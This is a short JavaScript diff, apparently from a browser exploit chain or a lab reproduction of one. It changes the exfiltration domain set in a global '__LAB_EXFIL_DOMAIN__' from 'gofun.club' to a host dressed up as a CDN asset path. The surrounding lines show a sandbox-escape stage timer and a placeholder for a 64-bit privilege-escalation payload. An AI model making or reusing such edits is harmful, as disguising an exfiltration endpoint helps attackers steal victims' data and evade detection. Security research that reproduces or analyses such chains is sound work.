@@ -1,4 +1,4 @@
-try{var __labG=(typeof globalThis!=="undefined"?globalThis:null);if(__labG)__labG.__LAB_EXFIL_DOMAIN__="gofun.club";}catch(e){}
+try{var __labG=(typeof globalThis!=="undefined"?globalThis:null);if(__labG)__labG.__LAB_EXFIL_DOMAIN__="static.cdncounter.net/assets";}catch(e){}
 (() => {
   sbx1_begin = Date.now();
   const peCode = "&v={{LPE_64BITE}}";
